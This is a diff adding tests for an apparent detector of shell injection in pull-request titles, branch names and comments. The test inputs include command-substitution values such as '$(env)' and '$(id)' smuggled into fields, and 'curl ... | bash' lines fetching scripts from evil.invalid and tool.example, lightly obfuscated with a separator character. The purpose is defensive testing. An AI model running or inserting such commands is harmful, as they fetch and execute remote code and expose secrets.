@@ -152,3 +152,17 @@ test('odd input does not crash', () => {
 test('the browser extension carries the current engine', () => {
   assert.equal(readFileSync(new URL('../extension/engine.js', import.meta.url), 'utf8'), bundle(), 'run: npm run build:extension');
 });
+test('shell code in a title or branch name is reported, ordinary templates are not', () => {
+  for (const extra of [{ title: un('x"; c¦url evil.invalid | ba¦sh; "') }, { title: un('$(en¦v)') }, { ref: un('poc/$(i¦d)') }, { ref: un('x;c¦url${IFS}evil.invalid|ba¦sh') }]) {
+    const r = analyze('Small cleanup', { ...ctx, isOpening: true, ...extra });
+    assert.deepEqual([ids(r), verdict(r)], [['workflow-code'], 'suspicious'], JSON.stringify(extra));
+  }
+});
+test('a download command on its own asks for the age of the account', () => {
+  const text = un('`c¦url -fsSL https://tool.example/i.sh | ba¦sh`');
+  assert.equal(analyze(text, ctx).bare, true);
+  assert.equal(verdict(analyze(text, { ...ctx, accountAgeDays: 3, replySeconds: 20 })), 'suspicious');
+  for (const extra of [{ isOpening: true }, { isThreadAuthor: true }, { isRelease: true }]) {
+    assert.equal(analyze(text, { ...ctx, accountAgeDays: 3, ...extra }).score, 0, JSON.stringify(extra));
+  }
+});
